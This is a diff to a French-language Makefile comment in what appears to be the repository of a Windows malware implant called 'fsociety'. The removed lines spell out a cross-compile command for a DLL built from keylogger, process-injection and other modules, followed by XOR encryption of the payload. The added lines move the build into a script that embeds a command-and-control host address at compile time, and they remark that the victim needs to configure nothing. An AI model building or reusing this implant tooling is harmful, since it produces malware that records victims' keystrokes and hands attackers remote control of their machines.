@@ -7,23 +7,14 @@
 # `-framework ApplicationServices` est un flag macOS. Elle échouait sur Linux.
 #
 # Construction réelle du payload Windows — cross-compile MinGW-w64 depuis
-# Linux, voir README §2. Commande canonique (depuis la racine du dépôt) :
+# Linux, depuis la racine du dépôt :
 #
-#   x86_64-w64-mingw32-gcc -m64 -shared -DBUILD_DLL -o fsociety.dll \
-#     implant/src/main.c \
-#     implant/src/modules/keylog/keylog.c \
-#     implant/src/modules/fivenine/fivenine.c \
-#     implant/src/modules/config/config.c \
-#     implant/src/modules/injection/injection.c \
-#     implant/src/modules/whiterose/whiterose.c \
-#     -Iimplant/include -Iimplant/src \
-#     -Iimplant/src/modules/fivenine -Iimplant/src/modules/keylog \
-#     -Iimplant/src/modules/config -Iimplant/src/modules/injection \
-#     -Iimplant/src/modules/whiterose \
-#     -lws2_32 -ladvapi32 -luser32 -lshell32 -lntdll
-#   python3 encrypt.py            # fsociety.dll -> fsociety.enc (XOR 0x5A)
+#   cp .env.example .env         # une fois ; C2_HOST = IP de l'hôte
+#   ./scripts/build_payload.sh   # DLL + EXE + fsociety.enc
 #
-# (sans -DBUILD_DLL pour le loader `fsociety.exe`, avec `-mwindows`.)
+# Le script lit .env et passe -DFS_C2_HOST/-DFS_C2_PORT au compilateur :
+# l'adresse C2 est embarquée au build, aucune IP n'est écrite dans les
+# sources, et la victime n'a rien à configurer.
 #
 # Ce Makefile ne produit rien et ne supprime aucun artefact committé
 # (`fsociety-implant`, `implant/build/*`, `fsociety.dll/.exe/.enc`) pour ne pas
